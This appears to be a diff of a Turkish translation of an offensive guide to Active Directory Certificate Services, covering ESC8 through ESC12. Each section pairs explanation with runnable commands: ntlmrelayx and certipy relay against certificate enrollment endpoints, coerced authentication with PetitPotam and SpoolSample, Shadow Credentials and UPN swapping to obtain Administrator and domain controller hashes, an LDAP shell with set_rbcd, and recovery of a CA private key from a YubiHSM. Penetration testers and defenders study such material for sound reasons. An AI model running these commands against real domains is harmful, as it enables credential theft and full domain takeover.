+AD CS, yöneticilerin yükleyebileceği ek sunucu rolleri aracılığıyla kullanıma sunulan çeşitli **HTTP tabanlı kayıt yöntemlerini** destekler. HTTP tabanlı sertifika kaydına yönelik bu arayüzler, **NTLM geçiş saldırılarına** karşı savunmasızdır. Bir saldırgan, **ele geçirilmiş bir makineden, gelen NTLM üzerinden kimlik doğrulaması yapan herhangi bir AD hesabını taklit edebilir**. Saldırgan, kurban hesabını taklit ederken bu web arayüzlerine erişerek **`User` veya `Machine` sertifika şablonlarını kullanarak istemci kimlik doğrulama sertifikası isteyebilir**.
 
-- **Web enrollment arayüzü** (`http://<caserver>/certsrv/` adresinde bulunan eski bir ASP uygulaması) varsayılan olarak yalnızca HTTP kullanır; bu da NTLM relay saldırılarına karşı koruma sağlamaz. Ayrıca Authorization HTTP header'ı üzerinden yalnızca NTLM kimlik doğrulamasına açıkça izin verir; bu nedenle Kerberos gibi daha güvenli kimlik doğrulama yöntemleri kullanılamaz.
-- **Certificate Enrollment Service** (CES), **Certificate Enrollment Policy** (CEP) Web Service ve **Network Device Enrollment Service** (NDES), varsayılan olarak Authorization HTTP header'ı üzerinden negotiate authentication'ı destekler. Negotiate authentication hem Kerberos'u hem de **NTLM'yi destekler**; böylece saldırgan relay saldırıları sırasında kimlik doğrulamayı **NTLM'ye düşürebilir**. Bu web servislerinde varsayılan olarak HTTPS etkin olsa da HTTPS tek başına **NTLM relay saldırılarına karşı koruma sağlamaz**. HTTPS servislerini NTLM relay saldırılarına karşı korumak, yalnızca HTTPS channel binding ile birlikte kullanıldığında mümkündür. Ne yazık ki AD CS, channel binding için gerekli olan IIS'teki Extended Protection for Authentication'ı etkinleştirmez.<sup>[[6]](#references)</sup>
+- **Web kayıt arayüzü** (`http://<caserver>/certsrv/` adresinde kullanılabilen eski bir ASP uygulaması), varsayılan olarak yalnızca HTTP kullanır ve bu da NTLM geçiş saldırılarına karşı koruma sağlamaz. Ayrıca, Authorization HTTP üstbilgisi üzerinden yalnızca NTLM kimlik doğrulamasına açıkça izin verir; bu nedenle Kerberos gibi daha güvenli kimlik doğrulama yöntemleri kullanılamaz.
+- **Sertifika Kayıt Hizmeti** (CES), **Sertifika Kayıt İlkesi** (CEP) Web Hizmeti ve **Ağ Cihazı Kayıt Hizmeti** (NDES), varsayılan olarak Authorization HTTP üstbilgisi üzerinden negotiate kimlik doğrulamasını destekler. Negotiate kimlik doğrulaması hem Kerberos'u hem de **NTLM'yi** **destekler** ; bu da saldırganın geçiş saldırıları sırasında kimlik doğrulamayı **NTLM'ye düşürmesine** olanak tanır. Bu web hizmetlerinde varsayılan olarak HTTPS etkin olsa da HTTPS tek başına **NTLM geçiş saldırılarına karşı koruma sağlamaz**. HTTPS hizmetlerini NTLM geçiş saldırılarından korumak, yalnızca HTTPS'nin kanal bağlamayla birlikte kullanılmasıyla mümkündür. Ne yazık ki AD CS, kanal bağlama için gereken IIS üzerindeki Kimlik Doğrulaması için Genişletilmiş Koruma'yı etkinleştirmez.<sup>[[6]](#references)</sup>
 
-NTLM relay saldırılarındaki yaygın bir **sorun**, NTLM oturumlarının **kısa süreli olması** ve saldırganın **NTLM signing gerektiren** servislerle etkileşim kuramamasıdır.
+NTLM geçiş saldırılarında yaygın bir **sorun** , **NTLM oturumlarının kısa sürmesi** ve saldırganın **NTLM imzalaması gerektiren** hizmetlerle etkileşim kuramamasıdır.
 
-Bununla birlikte, kullanıcı adına bir sertifika edinmek için NTLM relay saldırısından yararlanılarak bu sınırlama aşılabilir; çünkü oturumun süresini sertifikanın geçerlilik süresi belirler ve sertifika, **NTLM signing zorunlu kılan** servislerde kullanılabilir. Çalınmış bir sertifikanın nasıl kullanılacağına ilişkin talimatlar için bkz.:
+Bununla birlikte, kullanıcı için sertifika edinmek üzere NTLM geçiş saldırısından yararlanılarak bu kısıtlama aşılabilir; çünkü oturumun süresini sertifikanın geçerlilik süresi belirler ve sertifika, **NTLM imzalamasını zorunlu tutan** hizmetlerde kullanılabilir. Çalınmış bir sertifikanın nasıl kullanılacağına ilişkin yönergeler için bkz.:
 
 
 {{#ref}}
 account-persistence.md
 {{#endref}}
 
-NTLM relay saldırılarının bir diğer sınırlaması, **kurban hesabının saldırganın kontrolündeki bir makineye kimlik doğrulaması yapması gerekmesidir**. Saldırgan bu kimlik doğrulamayı bekleyebilir veya **zorlamaya** çalışabilir:
+NTLM geçiş saldırılarının bir başka kısıtlaması, **kurban hesabının saldırganın denetimindeki bir makinede kimlik doğrulaması yapması gerektiğidir**. Saldırgan ya bekleyebilir ya da bu kimlik doğrulamayı **zorlamaya** çalışabilir:
 
 
 {{#ref}}
 ../printers-spooler-service-abuse.md
 {{#endref}}
 
-### **Kötüye Kullanım**
+### <span class="translation-source-anchor" id="abuse-6"></span>**Kötüye kullanma**
 
-[**Certify**](https://github.com/GhostPack/Certify)’nin `cas` komutu **etkin HTTP AD CS endpoint'lerini** listeler:<sup>[[4]](#references)</sup>
+[**Certify**](https://github.com/GhostPack/Certify)’nin `cas` komutu, **etkin HTTP AD CS uç noktalarını** listeler:<sup>[[4]](#references)</sup>
 
 ```
 Certify.exe cas
@@ -483,7 +483,7 @@ Certify.exe cas
 
 <figure><img src="../../../images/image (72).png" alt=""><figcaption></figcaption></figure>
 
-`msPKI-Enrollment-Servers` özelliği, kurumsal Certificate Authority'ler (CA'ler) tarafından Certificate Enrollment Service (CES) uç noktalarını depolamak için kullanılır. Bu uç noktalar, **Certutil.exe** aracı kullanılarak ayrıştırılıp listelenebilir:
+`msPKI-Enrollment-Servers` özelliği, kurumsal Sertifika Yetkilileri (CA'lar) tarafından Sertifika Kayıt Hizmeti (CES) uç noktalarını depolamak için kullanılır. Bu uç noktalar, **Certutil.exe** aracı kullanılarak ayrıştırılıp listelenebilir:
 
 ```
 certutil.exe -enrollmentServerURL -config DC01.DOMAIN.LOCAL\DOMAIN-CA
@@ -498,7 +498,7 @@ Get-CertificationAuthority | select Name,Enroll* | Format-List *
 
 <figure><img src="../../../images/image (940).png" alt=""><figcaption></figcaption></figure>
 
-#### Certify ile Kötüye Kullanım
+#### <span class="translation-source-anchor" id="abuse-with-certify"></span>Certify ile kötüye kullanma
 
 ```bash
 ## In the victim machine
@@ -515,11 +515,11 @@ proxychains ntlmrelayx.py -t http://<AC Server IP>/certsrv/certfnsh.asp -smb2sup
 execute-assembly C:\SpoolSample\SpoolSample\bin\Debug\SpoolSample.exe <victim> <compromised>
 ```
 
-#### [Certipy](https://github.com/ly4k/Certipy) ile kötüye kullanım
+#### <span class="translation-source-anchor" id="abuse-with-certipy"></span>[Certipy](https://github.com/ly4k/Certipy) ile kötüye kullanma
 
-Sertifika isteği, varsayılan olarak Certipy tarafından `Machine` veya `User` şablonuna göre yapılır. Hangi şablonun kullanılacağı, relay edilen hesap adının `$` ile bitip bitmediğine göre belirlenir. Alternatif bir şablon belirtmek için `-template` parametresi kullanılabilir.
+Certipy, sertifika isteğini varsayılan olarak `Machine` veya `User` şablonuna göre yapar; hangisinin kullanılacağı, geçiş yapılan hesap adının `$` ile bitip bitmediğine bağlıdır. Alternatif bir şablon belirtmek için `-template` parametresi kullanılabilir.
 
-Ardından, kimlik doğrulamayı zorlamak için [PetitPotam](https://github.com/ly4k/PetitPotam) gibi bir teknik kullanılabilir. Domain controller'larla çalışırken `-template DomainController` belirtmek gerekir.
+Kimlik doğrulamayı zorlamak için [PetitPotam](https://github.com/ly4k/PetitPotam) gibi bir teknik kullanılabilir. Etki alanı denetleyicileri söz konusu olduğunda `-template DomainController` belirtilmelidir.
 
 ```bash
 certipy relay -ca ca.corp.local
@@ -534,159 +534,159 @@ Certipy v4.0.0 - by Oliver Lyak (ly4k)
 [*] Exiting...
 ```
 
-## Güvenlik Uzantısı Yok - ESC9 <a href="#id-5485" id="id-5485"></a>
+## <span class="translation-source-anchor" id="no-security-extension---esc9"></span>Güvenlik Uzantısı Yok - ESC9 <a href="#id-5485" id="id-5485"></a>
 
-### Açıklama
+### <span class="translation-source-anchor" id="explanation-10"></span>Açıklama
 
-ESC9 olarak adlandırılan **`msPKI-Enrollment-Flag`** değerindeki **`CT_FLAG_NO_SECURITY_EXTENSION`** (`0x80000`), `szOID_NTDS_CA_SECURITY_EXT` SID uzantısının sertifikaya eklenmemesine neden olur. Eski ESC9 örnekleri, KDC uyumluluk davranışına (`StrongCertificateBindingEnforcement=1`) veya ayrı bir zayıf Schannel eşleme yoluna dayanır. `1` değeri **geçmişe yönelik bir uyumluluk ayarıdır**, mevcut varsayılan değildir: Microsoft, KDC geçersiz kılma ayarının 9 Eylül 2025 tarihli Windows güvenlik güncellemesiyle artık desteklenmediğini belirtiyor. Eski bir yöntemi uygulamadan önce hedefin güncelleme durumunu ve kimlik doğrulama uç noktasını kontrol edin.<sup>[[7]](#references)</sup> Bkz. [Microsoft'un kullanıma sunma kılavuzu](https://support.microsoft.com/en-us/servicing/os/windows-server/2022/05/kb5014754-certificate-based-authentication-changes-on-windows-domain-controllers).
+**`CT_FLAG_NO_SECURITY_EXTENSION`** (`0x80000`) değeri, **`msPKI-Enrollment-Flag`** için ESC9 olarak anılır ve sertifikadan `szOID_NTDS_CA_SECURITY_EXT` SID uzantısını çıkarır. Eski ESC9 örnekleri, KDC uyumluluk davranışına (`StrongCertificateBindingEnforcement=1`) veya ayrı bir zayıf Schannel eşleme yoluna dayanır. `1` değeri **geçmişten kalma bir uyumluluk ayarıdır**; güncel varsayılan değildir: Microsoft, KDC geçersiz kılma ayarının 9 Eylül 2025 tarihli Windows güvenlik güncelleştirmesiyle desteklenmesinin sona erdiğini belirtiyor. Eski bir yöntemi uygulamadan önce hedefin gerçek güncelleştirme durumunu ve kimlik doğrulama uç noktasını kontrol edin.<sup>[[7]](#references)</sup> Bkz. [Microsoft'un dağıtım yönergeleri](https://support.microsoft.com/en-us/servicing/os/windows-server/2022/05/kb5014754-certificate-based-authentication-changes-on-windows-domain-controllers).
 
 Bu bayrağın ayarının önem kazandığı koşullar şunlardır:
 
-- Eski ve uyumlu bir KDC'de, etkin sertifika bağlama ilkesi eşlemeye izin verir; alternatif olarak Schannel uç noktası, `CertificateMappingMethods` bit `0x4` aracılığıyla UPN eşlemesini ayrıca etkinleştirir.
-- Sertifika, `msPKI-Enrollment-Flag` ayarında `CT_FLAG_NO_SECURITY_EXTENSION` bayrağıyla işaretlenmiştir.
+- Eski ve uyumlu bir KDC'de etkin sertifika bağlama ilkesi eşlemeye izin verir; alternatif olarak, Schannel uç noktası `CertificateMappingMethods` bit `0x4` aracılığıyla UPN eşlemesini ayrıca etkinleştirir.
+- Sertifika, `msPKI-Enrollment-Flag` ayarı içinde `CT_FLAG_NO_SECURITY_EXTENSION` bayrağıyla işaretlenmiştir.
 - Sertifikada herhangi bir istemci kimlik doğrulama EKU'su belirtilmiştir.
-- Başka bir hesabı ele geçirmek için herhangi bir hesap üzerinde `GenericWrite` izinleri mevcuttur.
+- Başka bir hesabı ele geçirmek amacıyla herhangi bir hesap üzerinde `GenericWrite` izinleri mevcuttur.
 
-### Kötüye Kullanım Senaryosu
+### <span class="translation-source-anchor" id="abuse-scenario"></span>Kötüye Kullanım Senaryosu
 
-`John@corp.local` kullanıcısının `Jane@corp.local` üzerinde `GenericWrite` izinleri olduğunu ve amacın `Administrator@corp.local` hesabını ele geçirmek olduğunu varsayalım. `Jane@corp.local` kullanıcısının kayıt olma iznine sahip olduğu `ESC9` sertifika şablonunun `msPKI-Enrollment-Flag` ayarında `CT_FLAG_NO_SECURITY_EXTENSION` bayrağı yapılandırılmıştır.
+`John@corp.local` kullanıcısının `Jane@corp.local` üzerinde `GenericWrite` izinlerine sahip olduğunu ve amacın `Administrator@corp.local` hesabını ele geçirmek olduğunu varsayalım. `Jane@corp.local` kullanıcısının kayıt olmasına izin verilen `ESC9` sertifika şablonunda, `msPKI-Enrollment-Flag` ayarı içinde `CT_FLAG_NO_SECURITY_EXTENSION` bayrağı yapılandırılmıştır.
 
-Başlangıçta, `John` kullanıcısının `GenericWrite` izni sayesinde `Shadow Credentials` kullanılarak `Jane` kullanıcısının hash'i elde edilir:
+Öncelikle, `John`'un `GenericWrite` izni sayesinde Shadow Credentials kullanılarak `Jane`'in özeti alınır:
 
 ```bash
 certipy shadow auto -username John@corp.local -password Passw0rd! -account Jane
 ```
 
-Daha sonra, `Jane`'in `userPrincipalName` değeri, `@corp.local` etki alanı kısmı bilerek atlanarak `Administrator` olarak değiştirilir:
+Ardından, `Jane`'in `userPrincipalName` değeri, etki alanı kısmı `@corp.local` bilerek çıkarılarak `Administrator` olarak değiştirilir:
 
 ```bash
 certipy account update -username John@corp.local -password Passw0rd! -user Jane -upn Administrator
 ```
 
-Bu değişiklik, `Administrator@corp.local`, `Administrator`'ın `userPrincipalName` değerinden farklı kaldığı için kısıtlamaları ihlal etmez.
+`Administrator@corp.local` değeri, `Administrator`'ın `userPrincipalName` değeri olarak hâlâ farklı olduğundan bu değişiklik kısıtlamaları ihlal etmez.
 
-Bunun ardından, savunmasız olarak işaretlenen `ESC9` sertifika şablonu `Jane` olarak istenir:
+Bunun ardından, güvenlik açığı olduğu işaretlenen `ESC9` sertifika şablonundan `Jane` adına sertifika istenir:
 
 ```bash
 certipy req -username jane@corp.local -hashes <hash> -ca corp-DC-CA -template ESC9
 ```
 
-Sertifikanın `userPrincipalName` değerinin `Administrator`'ı yansıttığı ve herhangi bir “object SID” içermediği not edilir.
+Sertifikanın `userPrincipalName` değerinin herhangi bir “nesne SID'si” olmadan `Administrator` değerini yansıttığı görülür.
 
-Ardından `Jane`'in `userPrincipalName` değeri orijinali olan `Jane@corp.local` olarak geri alınır:
+Daha sonra `Jane`'in `userPrincipalName` değeri, özgün değeri olan `Jane@corp.local` olarak geri alınır:
 
 ```bash
 certipy account update -username John@corp.local -password Passw0rd! -user Jane -upn Jane@corp.local
 ```
 
-Düzenlenen sertifikayla kimlik doğrulamayı denemek artık `Administrator@corp.local` hesabının NT hash'ini verir. Sertifikada domain belirtilmediğinden komutta `-domain <domain>` bulunmalıdır:
+Düzenlenen sertifikayla kimlik doğrulamaya çalışıldığında artık `Administrator@corp.local` hesabının NT özeti elde edilir. Sertifikada etki alanı belirtilmediğinden komutun `-domain <domain>` içermesi gerekir:
 
 ```bash
 certipy auth -pfx administrator.pfx -domain corp.local
 ```
 
-## Zayıf Sertifika Eşlemeleri - ESC10
+## <span class="translation-source-anchor" id="weak-certificate-mappings---esc10"></span>Zayıf Sertifika Eşlemeleri - ESC10
 
-### Açıklama
+### <span class="translation-source-anchor" id="explanation-11"></span>Açıklama
 
 ESC10 kapsamında genellikle iki ayrı sertifika eşleme ilkesi ele alınır. İlgili kimlik doğrulamayı gerçekten gerçekleştiren uç noktadaki ayarı inceleyin:
 
-- `HKEY_LOCAL_MACHINE\System\CurrentControlSet\Control\SecurityProviders\Schannel` altındaki Schannel `CertificateMappingMethods`, uygulama sunucusundaki TLS istemci sertifikası eşlemesini denetler. UPN biti `0x4` değeridir; güncellenmiş sistemlerde varsayılan değer `0x18` (`0x8 | 0x10`) şeklindedir.
-- `HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Services\Kdc` altındaki KDC `StrongCertificateBindingEnforcement`, geçmişte Kerberos sertifika bağlama uyumluluğunu denetliyordu. `1` değeri günümüzde güvenilir bir varsayılan değildir ve Microsoft, 9 Eylül 2025 Windows güvenlik güncellemesiyle bu geçersiz kılma ayarına yönelik desteği sonlandırdı. Bu ayarın durumu tek başına Schannel'ın UPN eşlemesini açıklamaz.<sup>[[7]](#references)</sup>
+- Schannel'deki `CertificateMappingMethods`, `HKEY_LOCAL_MACHINE\System\CurrentControlSet\Control\SecurityProviders\Schannel` altında uygulama sunucusunda TLS istemci sertifikası eşlemesini denetler. UPN biti `0x4`'tür; güncelleştirilmiş sistemlerde varsayılan değer `0x18` (`0x8 | 0x10`) olur.
+- `StrongCertificateBindingEnforcement` KDC ayarı, `HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Services\Kdc` altında Kerberos sertifika bağlama uyumluluğunu tarihsel olarak denetliyordu. `1` değeri günümüzde güvenilir bir varsayılan değildir ve Microsoft, 9 Eylül 2025 tarihli Windows güvenlik güncellemesiyle bu geçersiz kılma ayarına yönelik desteği sona erdirmiştir. Bu ayarın durumu tek başına Schannel'ın UPN eşlemesini açıklamaz.<sup>[[7]](#references)</sup>
 
 **Durum 1**
 
-Geçmişte, eski bir KDC `StrongCertificateBindingEnforcement=0` ayarını dikkate alıyordu; bu geçersiz kılma ayarı güncel yamalı sistemlerde artık desteklenmediğinden güncelleme düzeyini doğrulayın.
+Geçmişte, eski bir KDC `StrongCertificateBindingEnforcement=0` ayarını dikkate aldığında; bu geçersiz kılma ayarı güncel yamalı sistemlerde artık desteklenmediğinden güncelleme düzeyini doğrulayın.
 
 **Durum 2**
 
-Schannel istemci sertifikası uç noktasında `CertificateMappingMethods` UPN biti (`0x4`) etkin olduğunda. Bu, KDC güçlü bağlama zorlamasından ayrı bir ayardır ve yine de kaydedilebilir bir istemci kimlik doğrulama sertifikası ile eşlenen hesap özniteliğinin etkin kontrolünü gerektirir.
+Schannel istemci sertifikası uç noktasında `CertificateMappingMethods` ayarının UPN biti (`0x4`) etkin olduğunda. Bu, KDC güçlü bağlama zorlamasından ayrı bir ayardır ve eşlenmiş hesap özniteliği üzerinde etkin denetimin yanı sıra kaydedilebilir bir istemci kimlik doğrulama sertifikası gerektirir.
 
-### Kötüye Kullanım Durumu 1
+### <span class="translation-source-anchor" id="abuse-case-1"></span>Kötüye Kullanım Durumu 1
 
-KDC'nin hâlâ `StrongCertificateBindingEnforcement=0` ayarını dikkate aldığı eski bir dağıtımda, bir hesabın `userPrincipalName` özniteliği üzerindeki kontrol, başka bir hesaba yönelik zayıf eşleme yolunun bir parçası olabilir. Gerekli sertifika kaydı, eşleme, hedef kimlik ve başarılı kimlik doğrulama ayrı ayrı kontrol edilmelidir; tek başına bir `GenericWrite` ACE'si veya kayıt defteri değeri hesabın ele geçirildiğini göstermez.
+KDC'nin hâlâ `StrongCertificateBindingEnforcement=0` ayarını dikkate aldığı eski bir dağıtımda, bir hesabın `userPrincipalName` özniteliğini denetlemek, başka bir hesaba yönelik zayıf eşleme yolunun bir parçası olabilir. Gerekli sertifika kaydı, eşleme, hedef kimlik ve başarılı kimlik doğrulama ayrı ayrı kontrol edilmelidir; tek başına bir `GenericWrite` ACE'si veya kayıt defteri değeri hesabın ele geçirildiğini göstermez.
 
-Örneğin, `Jane@corp.local` üzerinde `GenericWrite` izinlerine sahip olan bir saldırgan, `Administrator@corp.local` hesabını ele geçirmeyi hedefler. İşlem ESC9'u izler ve herhangi bir sertifika şablonunun kullanılmasına olanak tanır.
+Örneğin, `Jane@corp.local` üzerinde `GenericWrite` izinlerine sahip olan bir saldırgan, `Administrator@corp.local` hesabını ele geçirmeyi hedefler. Yöntem ESC9'a benzer ve herhangi bir sertifika şablonunun kullanılmasına olanak tanır.
 
-İlk olarak `GenericWrite` yetkisinden yararlanılarak Shadow Credentials aracılığıyla `Jane`'in hash'i elde edilir.
+Öncelikle, `Jane`'in karması `GenericWrite` izninden yararlanılarak Shadow Credentials aracılığıyla alınır.
 
 ```bash
 certipy shadow autho -username John@corp.local -p Passw0rd! -a Jane
 ```
 
-Ardından, kısıtlama ihlalini önlemek için `@corp.local` kısmı bilerek atlanarak `Jane`'in `userPrincipalName` değeri `Administrator` olarak değiştirilir.
+Ardından, kısıtlama ihlalini önlemek için `@corp.local` kısmı bilerek atlanarak `Jane`'in `userPrincipalName` özniteliği `Administrator` olarak değiştirilir.
 
 ```bash
 certipy account update -username John@corp.local -password Passw0rd! -user Jane -upn Administrator
 ```
 
-Bunun ardından, istemci kimlik doğrulamasını etkinleştiren bir sertifika, varsayılan `User` şablonu kullanılarak `Jane` adına talep edilir.
+Daha sonra, varsayılan `User` şablonu kullanılarak `Jane` adına istemci kimlik doğrulamayı etkinleştiren bir sertifika istenir.
 
 ```bash
 certipy req -ca 'corp-DC-CA' -username Jane@corp.local -hashes <hash>
 ```
 
-`Jane`'in `userPrincipalName` değeri daha sonra orijinal haline, `Jane@corp.local` olarak geri döndürülür.
+Ardından `Jane`'in `userPrincipalName` özniteliği özgün değeri olan `Jane@corp.local` olarak geri alınır.
 
 ```bash
 certipy account update -username John@corp.local -password Passw0rd! -user Jane -upn Jane@corp.local
 ```
 
-Elde edilen sertifikayla kimlik doğrulaması, `Administrator@corp.local` hesabının NT hash'ini verir; sertifikada etki alanı bilgileri bulunmadığından komutta etki alanının belirtilmesi gerekir.
+Elde edilen sertifikayla kimlik doğrulaması, `Administrator@corp.local` hesabının NT karmasını verir. Sertifikada etki alanı bilgisi bulunmadığından komutta etki alanının belirtilmesi gerekir.
 
 ```bash
 certipy auth -pfx administrator.pfx -domain corp.local
 ```
 
-### Kötüye Kullanım Senaryosu 2
+### <span class="translation-source-anchor" id="abuse-case-2"></span>Kötüye Kullanım Durumu 2
 
-`CertificateMappingMethods`, `UPN` bit bayrağını (`0x4`) içeriyorsa, `GenericWrite` izinlerine sahip A hesabı, `userPrincipalName` özelliği olmayan tüm B hesaplarını; makine hesapları ve yerleşik etki alanı yöneticisi `Administrator` da dahil olmak üzere, ele geçirebilir.
+`CertificateMappingMethods` ayarı `UPN` bit bayrağını (`0x4`) içeriyorsa, `GenericWrite` izinlerine sahip A hesabı, `userPrincipalName` özelliği bulunmayan tüm B hesaplarını (makine hesapları ve yerleşik etki alanı yöneticisi `Administrator` dâhil) ele geçirebilir.
 
-Buradaki amaç, `GenericWrite` izninden yararlanarak önce Shadow Credentials aracılığıyla `Jane`'in hash'ini elde etmek ve ardından `DC$@corp.local` hesabını ele geçirmektir.
+Buradaki amaç, `DC$@corp.local` hesabını ele geçirmektir. Bunun için önce `GenericWrite` izninden yararlanılarak Shadow Credentials aracılığıyla `Jane`'in karması alınır.
 
 ```bash
 certipy shadow auto -username John@corp.local -p Passw0rd! -account Jane
 ```
 
-`Jane`'in `userPrincipalName` değeri daha sonra `DC$@corp.local` olarak ayarlanır.
+Ardından `Jane`'in `userPrincipalName` özniteliği `DC$@corp.local` olarak ayarlanır.
 
 ```bash
 certipy account update -username John@corp.local -password Passw0rd! -user Jane -upn 'DC$@corp.local'
 ```
 
-Varsayılan `User` şablonu kullanılarak `Jane` adına istemci kimlik doğrulaması sertifikası istenir.
+Varsayılan `User` şablonu kullanılarak `Jane` adına istemci kimlik doğrulama sertifikası istenir.
 
 ```bash
 certipy req -ca 'corp-DC-CA' -username Jane@corp.local -hashes <hash>
 ```
 
-`Jane`'in `userPrincipalName` değeri bu işlemden sonra orijinal haline döndürülür.
+Bu işlemden sonra `Jane`'in `userPrincipalName` özniteliği özgün değerine döndürülür.
 
 ```bash
 certipy account update -username John@corp.local -password Passw0rd! -user Jane -upn 'Jane@corp.local'
 ```
 
-Schannel üzerinden kimlik doğrulaması yapmak için Certipy’nin `-ldap-shell` seçeneği kullanılır ve kimlik doğrulamasının başarılı olduğu `u:CORP\DC$` ile belirtilir.
+Schannel aracılığıyla kimlik doğrulamak için Certipy'nin `-ldap-shell` seçeneği kullanılır; kimlik doğrulamanın `u:CORP\DC$` olarak başarılı olduğu belirtilir.
 
 ```bash
 certipy auth -pfx dc.pfx -dc-ip 172.16.126.128 -ldap-shell
 ```
 
-LDAP shell üzerinden `set_rbcd` gibi komutlar, Resource-Based Constrained Delegation (RBCD) saldırılarını etkinleştirerek etki alanı denetleyicisinin ele geçirilmesine yol açabilir.
+LDAP kabuğunda `set_rbcd` gibi komutlar, Kaynak Tabanlı Kısıtlı Yetkilendirme (RBCD) saldırılarını mümkün kılar ve etki alanı denetleyicisinin ele geçirilmesine yol açabilir.
 
 ```bash
 certipy auth -pfx dc.pfx -dc-ip 172.16.126.128 -ldap-shell
 ```
 
-Bu güvenlik açığı, `userPrincipalName` değeri olmayan veya bu değer `sAMAccountName` ile eşleşmeyen tüm kullanıcı hesaplarını da kapsar. Varsayılan olarak `userPrincipalName` değeri bulunmayan `Administrator@corp.local` hesabı, yükseltilmiş LDAP ayrıcalıkları nedeniyle öncelikli bir hedeftir.
+Bu güvenlik açığı, `userPrincipalName` değeri olmayan veya bu değer `sAMAccountName` ile eşleşmeyen tüm kullanıcı hesapları için de geçerlidir. Varsayılan olarak `userPrincipalName` değeri bulunmayan ve yüksek LDAP ayrıcalıklarına sahip olan `Administrator@corp.local` hesabı başlıca hedeflerden biridir.
 
-## NTLM'yi ICPR'ye aktarma - ESC11
+## <span class="translation-source-anchor" id="relaying-ntlm-to-icpr---esc11"></span>NTLM'yi ICPR'ye aktarma - ESC11
 
-### Açıklama
+### <span class="translation-source-anchor" id="explanation-12"></span>Açıklama
 
-CA Server, `IF_ENFORCEENCRYPTICERTREQUEST` ile yapılandırılmamışsa RPC hizmeti üzerinden imzalama olmadan NTLM relay saldırıları gerçekleştirilebilir. [Buradaki referans](https://blog.compass-security.com/2022/11/relaying-to-ad-certificate-services-over-rpc/).<sup>[[10]](#references)</sup>
+CA Sunucusu `IF_ENFORCEENCRYPTICERTREQUEST` ile yapılandırılmamışsa RPC hizmeti üzerinden imza olmadan NTLM aktarma saldırıları gerçekleştirilebilir. [Başvuru burada](https://blog.compass-security.com/2022/11/relaying-to-ad-certificate-services-over-rpc/).<sup>[[10]](#references)</sup>
 
-`Enforce Encryption for Requests` ayarının devre dışı olup olmadığını belirlemek için `certipy` kullanabilirsiniz. certipy, `ESC11` güvenlik açıklarını gösterir.
+`certipy` kullanarak `Enforce Encryption for Requests` seçeneğinin devre dışı olup olmadığını numaralandırabilirsiniz. certipy, `ESC11` güvenlik açıklarını gösterir.
 
 ```bash
 $ certipy find -u <user>@domain.local -p 'password' -dc-ip 192.168.100.100 -stdout
@@ -705,9 +705,9 @@ Certificate Authorities
 
 ```
 
-### Kötüye Kullanım Senaryosu
+### <span class="translation-source-anchor" id="abuse-scenario-1"></span>Kötüye Kullanım Senaryosu
 
-Bir relay server kurmak gerekir:
+Bir aktarma sunucusu kurmanız gerekir:
 
 ```bash
 $ certipy relay -target 'rpc://DC01.domain.local' -ca 'DC01-CA' -dc-ip 192.168.100.100
@@ -728,31 +728,31 @@ Certipy v4.7.0 - by Oliver Lyak (ly4k)
 [*] Exiting...
 ```
 
-Not: DomainController için `-template` belirtmeliyiz.
+Not: Etki alanı denetleyicileri için DomainController'da `-template` belirtmeliyiz.
 
-Veya [sploutchy'nin impacket fork'unu](https://github.com/sploutchy/impacket) kullanarak:
+Ya da [impacket'in sploutchy çatalını](https://github.com/sploutchy/impacket) kullanabilirsiniz:
 
 ```bash
 $ ntlmrelayx.py -t rpc://192.168.100.100 -rpc-mode ICPR -icpr-ca-name DC01-CA -smb2support
 ```
 
-## YubiHSM ile ADCS CA'ya shell erişimi - ESC12
+## <span class="translation-source-anchor" id="shell-access-to-adcs-ca-with-yubihsm---esc12"></span>YubiHSM ile ADCS CA'ya kabuk erişimi - ESC12
 
-### Açıklama
+### <span class="translation-source-anchor" id="explanation-13"></span>Açıklama
 
-Yöneticiler, Certificate Authority'yi "Yubico YubiHSM2" gibi harici bir cihazda depolayacak şekilde ayarlayabilir.
+Yöneticiler, Sertifika Yetkilisini sertifikaları "Yubico YubiHSM2" gibi harici bir aygıtta depolayacak şekilde yapılandırabilir.
 
-USB cihazı CA sunucusuna USB bağlantı noktası üzerinden bağlanmışsa veya CA sunucusu sanal makineyse USB cihaz sunucusu kullanılıyorsa, Key Storage Provider'ın YubiHSM'de anahtar oluşturup kullanabilmesi için bir kimlik doğrulama anahtarı (bazen "parola" olarak anılır) gerekir.
+USB aygıtı CA sunucusuna bir USB bağlantı noktası üzerinden bağlanırsa veya CA sunucusu sanal makine olduğunda bir USB aygıt sunucusu kullanılırsa, Anahtar Depolama Sağlayıcısının YubiHSM'de anahtar oluşturup kullanabilmesi için bir kimlik doğrulama anahtarı (bazen "parola" olarak anılır) gerekir.
 
-Bu anahtar/parola, kayıt defterinde `HKEY_LOCAL_MACHINE\SOFTWARE\Yubico\YubiHSM\AuthKeysetPassword` altında düz metin olarak saklanır.
+Bu anahtar/parola, kayıt defterinde `HKEY_LOCAL_MACHINE\SOFTWARE\Yubico\YubiHSM\AuthKeysetPassword` düz metin olarak saklanır.
 
-[Buradaki](https://pkiblog.knobloch.info/esc12-shell-access-to-adcs-ca-with-yubihsm) referansa bakın.<sup>[[11]](#references)</sup>
+Başvuru [burada](https://pkiblog.knobloch.info/esc12-shell-access-to-adcs-ca-with-yubihsm).<sup>[[11]](#references)</sup>
 
-### Kötüye Kullanım Senaryosu
+### <span class="translation-source-anchor" id="abuse-scenario-2"></span>Kötüye Kullanım Senaryosu
 
-Shell erişimi elde ettiğinizde CA'nın özel anahtarı fiziksel bir USB cihazında saklanıyorsa, anahtarı kurtarmak mümkündür.
+CA'nın özel anahtarı fiziksel bir USB aygıtında saklanıyorsa, kabuk erişimi elde ettiğinizde anahtarı kurtarmanız mümkündür.
 
-Öncelikle CA sertifikasını (bu herkese açıktır) edinmeniz gerekir, ardından:
+Öncelikle CA sertifikasını (bu herkese açıktır) edinmeniz, ardından şunları yapmanız gerekir:
 
 ```cmd
 # import it to the user store with CA certificate
@@ -762,15 +762,15 @@ $ certutil -addstore -user my <CA certificate file>
 $ certutil -csp "YubiHSM Key Storage Provider" -repairstore -user my <CA Common Name>
 ```
 
-Son olarak, CA sertifikasını ve özel anahtarını kullanarak rastgele yeni bir sertifika oluşturmak için certutil `-sign` komutunu kullanın.
+Son olarak, CA sertifikasını ve özel anahtarını kullanarak rastgele bir yeni sertifika oluşturmak için certutil `-sign` komutunu kullanın.
 
-## OID Group Link Abuse - ESC13
